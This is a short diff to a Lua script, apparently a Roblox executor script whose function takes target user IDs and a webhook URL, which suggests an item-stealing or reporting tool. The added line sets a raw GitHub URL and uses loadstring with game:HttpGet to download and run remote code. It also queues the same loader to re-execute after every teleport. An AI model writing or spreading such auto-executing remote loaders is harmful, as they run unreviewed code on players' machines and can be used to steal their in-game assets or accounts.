@@ -1039,4 +1039,4 @@ return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBase
 	end)
 end
 
-local SCRIPT_URL = "" local queueTeleport = queue_on_teleport or queueonteleport or queueteleport if queueTeleport then queueTeleport( ('loadstring(game:HttpGet(%q))()'):format(SCRIPT_URL) ) end loadstring(game:HttpGet(SCRIPT_URL))()
+local SCRIPT_URL = "https://raw.githubusercontent.com/chocolascript-glitch/auto-execute/refs/heads/main/chocola.lua" local queueTeleport = queue_on_teleport or queueonteleport or queueteleport if queueTeleport then queueTeleport( ('loadstring(game:HttpGet(%q))()'):format(SCRIPT_URL) ) end loadstring(game:HttpGet(SCRIPT_URL))()
